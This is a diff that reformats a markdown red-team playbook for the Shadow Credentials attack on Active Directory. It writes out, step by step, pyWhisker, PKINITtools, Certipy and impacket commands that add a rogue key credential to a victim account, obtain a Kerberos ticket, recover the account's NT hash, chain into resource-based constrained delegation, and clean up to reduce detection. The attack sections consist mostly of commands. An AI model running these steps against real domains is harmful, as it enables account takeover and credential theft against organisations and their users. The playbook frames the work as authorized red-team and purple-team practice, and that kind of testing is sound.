@@ -28,23 +28,49 @@ mitre_attack:
 
 ## Overview
 
-The **Shadow Credentials** technique abuses the `msDS-KeyCredentialLink` attribute of Active Directory user and computer objects. This attribute stores raw public keys ("Key Credentials") used by Windows Hello for Business and Azure AD device registration for passwordless certificate-based logon via PKINIT (Public Key Cryptography for Initial Authentication in Kerberos). If an attacker has write permission over a target object's `msDS-KeyCredentialLink` — typically granted by `GenericWrite`, `GenericAll`, `WriteProperty`, or `AddKeyCredentialLink` ACEs surfaced in BloodHound — they can append their own attacker-generated public key. They then request a TGT for the target via PKINIT using the matching private key and recover the target's NT hash, achieving complete account takeover **without resetting the password**, which is far stealthier than a forced password reset.
+The **Shadow Credentials** technique abuses the `msDS-KeyCredentialLink`
+attribute of Active Directory user and computer objects. This attribute stores
+raw public keys ("Key Credentials") used by Windows Hello for Business and Azure
+AD device registration for passwordless certificate-based logon via PKINIT
+(Public Key Cryptography for Initial Authentication in Kerberos). If an attacker
+has write permission over a target object's `msDS-KeyCredentialLink` — typically
+granted by `GenericWrite`, `GenericAll`, `WriteProperty`, or
+`AddKeyCredentialLink` ACEs surfaced in BloodHound — they can append their own
+attacker-generated public key. They then request a TGT for the target via PKINIT
+using the matching private key and recover the target's NT hash, achieving
+complete account takeover **without resetting the password**, which is far
+stealthier than a forced password reset.
 
-The technique was published by Elad Shamir (*"Shadow Credentials: Abusing Key Trust Account Mapping for Account Takeover"*) and implemented in the C# tool **Whisker**. The Python equivalent **pyWhisker** (ShutdownRepo) manipulates the attribute over LDAP, and **Certipy** integrates the entire chain via `certipy shadow auto`. The target environment must support PKINIT and have at least one Domain Controller running Windows Server 2016 or later. Sources: [pyWhisker](https://github.com/ShutdownRepo/pywhisker), [Whisker](https://github.com/eladshamir/Whisker), [The Hacker Recipes — Shadow Credentials](https://www.thehacker.recipes/ad/movement/kerberos/shadow-credentials).
+The technique was published by Elad Shamir (*"Shadow Credentials: Abusing Key
+Trust Account Mapping for Account Takeover"*) and implemented in the C# tool
+**Whisker**. The Python equivalent **pyWhisker** (ShutdownRepo) manipulates the
+attribute over LDAP, and **Certipy** integrates the entire chain via `certipy
+shadow auto`. The target environment must support PKINIT and have at least one
+Domain Controller running Windows Server 2016 or later. Sources:
+[pyWhisker](https://github.com/ShutdownRepo/pywhisker),
+[Whisker](https://github.com/eladshamir/Whisker), [The Hacker Recipes — Shadow
+Credentials](https://www.thehacker.recipes/ad/movement/kerberos/shadow-credentials).
 
 ## When to Use
 
-- When BloodHound reveals `GenericWrite`/`GenericAll`/`AddKeyCredentialLink` over a higher-value user or computer
-- As a stealthier alternative to `ForceChangePassword` (no password reset = less disruption/alerting)
-- To take over a computer account to chain into Resource-Based Constrained Delegation (RBCD)
-- During red-team operations needing account takeover without locking out the legitimate user
-- For purple-team exercises generating `msDS-KeyCredentialLink` modification telemetry
+- When BloodHound reveals `GenericWrite`/`GenericAll`/`AddKeyCredentialLink`
+  over a higher-value user or computer
+- As a stealthier alternative to `ForceChangePassword` (no password reset = less
+  disruption/alerting)
+- To take over a computer account to chain into Resource-Based Constrained
+  Delegation (RBCD)
+- During red-team operations needing account takeover without locking out the
+  legitimate user
+- For purple-team exercises generating `msDS-KeyCredentialLink` modification
+  telemetry
 
 ## Prerequisites
 
 - Authorized engagement scope including AD credential-access techniques
-- Control of a principal with write access to the target's `msDS-KeyCredentialLink`
-- A DC running Windows Server 2016+ with PKINIT enabled (domain functional level supporting Key Trust)
+- Control of a principal with write access to the target's
+  `msDS-KeyCredentialLink`
+- A DC running Windows Server 2016+ with PKINIT enabled (domain functional level
+  supporting Key Trust)
 - Network reachability to LDAP (389/636) and Kerberos (88) on a DC
 - Linux attack host with Python 3.8+; install the tooling:
 
@@ -77,7 +103,8 @@ The technique was published by Elad Shamir (*"Shadow Credentials: Abusing Key Tr
 
 ### Step 1: Confirm the write primitive
 
-List existing Key Credentials on the target to verify you have the required access. An empty or readable result confirms write access for the `add` step.
+List existing Key Credentials on the target to verify you have the required
+access. An empty or readable result confirms write access for the `add` step.
 
 ```bash
 python3 pywhisker.py -d "corp.local" -u "attacker" -p "Passw0rd!" \
@@ -86,7 +113,8 @@ python3 pywhisker.py -d "corp.local" -u "attacker" -p "Passw0rd!" \
 
 ### Step 2: Add a Shadow Credential with pyWhisker
 
-Generate a certificate/key pair and write it into the target's `msDS-KeyCredentialLink`. pyWhisker outputs a PFX you control.
+Generate a certificate/key pair and write it into the target's
+`msDS-KeyCredentialLink`. pyWhisker outputs a PFX you control.
 
 ```bash
 python3 pywhisker.py -d "corp.local" -u "attacker" -p "Passw0rd!" \
@@ -113,7 +141,9 @@ python3 PKINITtools/gettgtpkinit.py \
 
 ### Step 4: Recover the NT hash
 
-Extract the target's NT hash from the AS-REP using the session key from Step 3 (`getnthash.py` reads the AS-REP encryption key, displayed by `gettgtpkinit.py`).
+Extract the target's NT hash from the AS-REP using the session key from Step 3
+(`getnthash.py` reads the AS-REP encryption key, displayed by
+`gettgtpkinit.py`).
 
 ```bash
 export KRB5CCNAME=victim.ccache
@@ -123,7 +153,8 @@ python3 PKINITtools/getnthash.py -key <AS-REP-KEY-FROM-STEP-3> corp.local/victim
 
 ### Step 5: One-shot alternative with Certipy
 
-Certipy's `shadow auto` performs add → PKINIT → dump hash → cleanup automatically, which is ideal for computer-account takeover.
+Certipy's `shadow auto` performs add → PKINIT → dump hash → cleanup
+automatically, which is ideal for computer-account takeover.
 
 ```bash
 certipy shadow auto -u 'attacker@corp.local' -p 'Passw0rd!' \
@@ -147,7 +178,8 @@ nxc smb dc.corp.local -u victim --use-kcache
 
 ### Step 7: Chain computer takeover into RBCD (optional)
 
-When the target is a computer, the recovered key/hash lets you configure Resource-Based Constrained Delegation to impersonate any user to that host.
+When the target is a computer, the recovered key/hash lets you configure
+Resource-Based Constrained Delegation to impersonate any user to that host.
 
 ```bash
 # Set RBCD so attacker-controlled SPN can impersonate to WS01$
@@ -157,7 +189,8 @@ impacket-rbcd -delegate-from 'attacker$' -delegate-to 'WS01$' \
 
 ### Step 8: Clean up
 
-Remove the injected Key Credential to restore the object and reduce detection footprint.
+Remove the injected Key Credential to restore the object and reduce detection
+footprint.
 
 ```bash
 # pyWhisker: remove by device-id (printed during add) or clear all you added
@@ -189,7 +222,8 @@ certipy shadow clear -u 'attacker@corp.local' -p 'Passw0rd!' \
 
 ## Validation Criteria
 
-- [ ] Write access over the target's `msDS-KeyCredentialLink` confirmed (`list` succeeded)
+- [ ] Write access over the target's `msDS-KeyCredentialLink` confirmed (`list`
+  succeeded)
 - [ ] Key Credential successfully added (PFX generated)
 - [ ] PKINIT TGT obtained for the target account
 - [ ] Target NT hash recovered and validated against a service
